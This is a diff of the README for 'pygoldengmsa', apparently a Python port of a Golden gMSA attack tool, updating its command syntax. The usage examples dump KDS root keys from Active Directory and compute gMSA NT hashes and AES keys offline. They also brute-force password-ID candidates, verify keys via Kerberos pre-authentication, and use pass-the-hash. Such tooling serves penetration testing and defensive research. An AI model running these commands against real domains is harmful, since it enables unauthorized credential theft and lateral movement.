@@ -9,6 +9,9 @@ The original C# tool relies on Windows' `kdscli.dll` via P/Invoke. This project 
 - **gMSA Enumeration** — List all gMSA accounts in a domain with their SID, password ID, and linked KDS Root Key
 - **KDS Root Key Dump** — Extract KDS Root Keys with full Base64 blob for offline use
 - **Offline Password Computation** — Compute gMSA NT hashes from a KDS Root Key without touching the DC again
+- **Wordlist Generation & Batch Hashing** — Generate all 1024 msds-ManagedPasswordID candidates and compute NT/AES keys for each offline
+- **Online Verification (--verify)** — Identify the correct candidate automatically via Kerberos AS-REQ pre-auth against the KDC
+- **Blob Conversion** — Convert a password blob to NTLM and Kerberos AES keys
 - **Multiple Authentication Methods** — Password, Pass-the-Hash (PTH), Pass-the-Ticket (PTT), Kerberos
 - **Cross-Platform** — Runs on Linux, macOS, and Windows (no `kdscli.dll` dependency)
 
@@ -37,25 +40,39 @@ sudo apt install libldap2-dev libsasl2-dev gcc
 
 ## Usage
 
+All commands follow the same pattern: **`pygoldengmsa <command> [positional args] [flags]`** — the command always comes first, positional arguments (like SID) come next, and all flags (authentication, domain, etc.) come last.
+
+```
+pygoldengmsa <command> [positional] [flags]
+```
+
 https://github.com/user-attachments/assets/7e48ad7b-21eb-4230-bd3c-11f5ccea4abd
 
 ### Authentication
 
+Authentication flags go **after** the command, not before:
+
 ```bash
 # Password authentication
-pygoldengmsa -u 'user@domain.local' -p 'Password1' -d domain.local --dc-ip 10.0.0.1 <command>
+pygoldengmsa gmsainfo -u 'user@domain.local' -p 'Password1' -d domain.local --dc-ip 10.0.0.1
 
 # Pass-the-Hash
-pygoldengmsa -u 'admin' -d domain.local --dc-ip 10.0.0.1 --nt-hash aad3b435b51404ee:31d6cfe0d16ae931 <command>
+pygoldengmsa gmsainfo -u 'admin' -d domain.local --dc-ip 10.0.0.1 --nt-hash aad3b435b51404ee:31d6cfe0d16ae931
 
 # Kerberos (ccache)
-pygoldengmsa -u 'admin' -d domain.local --dc-ip 10.0.0.1 --ccache admin.ccache <command>
+pygoldengmsa gmsainfo -u 'admin' -d domain.local --dc-ip 10.0.0.1 --ccache admin.ccache
 ```
 
 ### Enumerate gMSA Accounts
 
 ```bash
-pygoldengmsa -u 'user@domain.local' -p 'Pass' -d domain.local --dc-ip 10.0.0.1 gmsainfo
+pygoldengmsa gmsainfo -u 'user@domain.local' -p 'Pass' -d domain.local --dc-ip 10.0.0.1
+```
+
+Query a specific gMSA by passing its SID as a positional argument:
+
+```bash
+pygoldengmsa gmsainfo S-1-5-21-...-1104 -u 'user@domain.local' -p 'Pass' -d domain.local --dc-ip 10.0.0.1
 ```
 
 ```
@@ -72,7 +89,13 @@ L2 Index:               28
 ### Dump KDS Root Keys
 
 ```bash
-pygoldengmsa -u 'user@domain.local' -p 'Pass' -d domain.local --dc-ip 10.0.0.1 kdsinfo
+pygoldengmsa kdsinfo -u 'user@domain.local' -p 'Pass' -d domain.local --dc-ip 10.0.0.1
+```
+
+Dump a specific root key by GUID:
+
+```bash
+pygoldengmsa kdsinfo --guid ce084ce9-df54-2fb4-4031-72b0e32860d7 -u 'user@domain.local' -p 'Pass' -d domain.local
 ```
 
 ![Dump KDS Root Keys](docs/dumpKDS.png)
@@ -80,8 +103,7 @@ pygoldengmsa -u 'user@domain.local' -p 'Pass' -d domain.local --dc-ip 10.0.0.1 k
 ### Compute gMSA Password (Online)
 
 ```bash
-pygoldengmsa -u 'user@domain.local' -p 'Pass' -d domain.local --dc-ip 10.0.0.1 \
-    compute --sid S-1-5-21-...-1104
+pygoldengmsa compute S-1-5-21-...-1104 -u 'user@domain.local' -p 'Pass' -d domain.local --dc-ip 10.0.0.1
 ```
 
 ```
@@ -96,8 +118,7 @@ NT Hash (LM:NT):         aad3b435b51404eeaad3b435b51404ee:1c368c74ef1bcbd4892c95
 Extract the KDS Root Key blob and Password ID from a previous `kdsinfo`/`gmsainfo` run, then compute without network access:
 
 ```bash
-pygoldengmsa compute \
-    --sid S-1-5-21-...-1104 \
+pygoldengmsa compute S-1-5-21-...-1104 \
     --kdskey 'AQAAAOlMCM5U37Qv...<base64>...' \
     --pwdid 'AQAAAEtEU0sC...<base64>...'
 ```
@@ -109,8 +130,7 @@ pygoldengmsa compute \
 When you have the KDS root key but not the original `msds-ManagedPasswordID` attribute value, generate all L1/L2 index combinations (1024 candidates) for offline password cracking:
 
 ```bash
-pygoldengmsa -d domain.local -f domain.local \
-    wordlist -g f06c3c8d-b2c2-4cc6-9a1a-8b3b3c82b9f0
+pygoldengmsa wordlist -g f06c3c8d-b2c2-4cc6-9a1a-8b3b3c82b9f0 -d domain.local -f domain.local
 ```
 
 `-g` must be the `cn` GUID of the msKds-ProvRootKey object that protects the target gMSA, and `-d`/`-f` the domain/forest names as embedded in the real password ID.
@@ -120,8 +140,7 @@ pygoldengmsa -d domain.local -f domain.local \
 Feed the generated wordlist file back to `compute` with the leaked KDS root key to derive one NT hash per candidate, without any network access:
 
 ```bash
-pygoldengmsa compute \
-    --sid S-1-5-21-...-1104 \
+pygoldengmsa compute S-1-5-21-...-1104 \
     --kdskey 'AQAAAOlMCM5U37Qv...<base64>...' \
     --pwdid-file f06c3c8d-b2c2-4cc6-9a1a-8b3b3c82b9f0.txt
 ```
@@ -142,11 +161,11 @@ The output file contains one NT hash per line, in the same order as the wordlist
 Newer Windows Server versions prefer Kerberos AES over NTLM. Use `--hash-type aes256` to have `compute` derive the Kerberos AES-256 key for every candidate instead, using the RFC 3962 string-to-key function with the machine-account salt (requires the gMSA account name and domain):
 
 ```bash
-pygoldengmsa -d domain.local -u svc_sql$ compute \
-    --sid S-1-5-21-...-1104 \
+pygoldengmsa compute S-1-5-21-...-1104 \
     --kdskey 'QUR7C+QGFtb...<base64 msKds-RootKeyData>...' \
     --pwdid-file f06c3c8d-b2c2-4cc6-9a1a-8b3b3c82b9f0.txt \
-    --hash-type aes256
+    --hash-type aes256 \
+    -u svc_sql$ -d domain.local
 ```
 
 ```
@@ -165,12 +184,12 @@ One AES-256 key per line, in the same order as the input file. Verify the correc
 Instead of checking the 1024 candidate keys by hand, pass `--verify`: after writing the key file, the tool sends a Kerberos AS-REQ (PA-ENC-TIMESTAMP pre-authentication) for every candidate against `--dc-ip` and reports the one the KDC accepts. A key that yields a TGT instead of `KDC_ERR_PREAUTH_FAILED` is the correct one — the over-pass-the-hash validation of the C# tool:
 
 ```bash
-pygoldengmsa -d domain.local -u svc_sql$ --dc-ip 10.0.0.1 compute \
-    --sid S-1-5-21-...-1104 \
+pygoldengmsa compute S-1-5-21-...-1104 \
     --kdskey 'QUR7C+QGFtb...<base64 msKds-RootKeyData>...' \
     --pwdid-file f06c3c8d-b2c2-4cc6-9a1a-8b3b3c82b9f0.txt \
     --hash-type aes256 \
-    --verify
+    --verify \
+    -u svc_sql$ -d domain.local --dc-ip 10.0.0.1
 ```
 
 ```
@@ -191,8 +210,7 @@ Verification is an online operation: each rejected candidate generates a pre-aut
 Once you have identified the correct gMSA password blob (the "Password Blob (Base64)" printed by `compute`), convert it to Kerberos AES keys for over-pass-the-hash against AES-enabled domains:
 
 ```bash
-pygoldengmsa -d domain.local -u svc_sql$ convert \
-    -b 'DNcfjC58...<base64 password blob>...'
+pygoldengmsa convert -b 'DNcfjC58...<base64 password blob>...' -u svc_sql$ -d domain.local
 ```
 
 ```
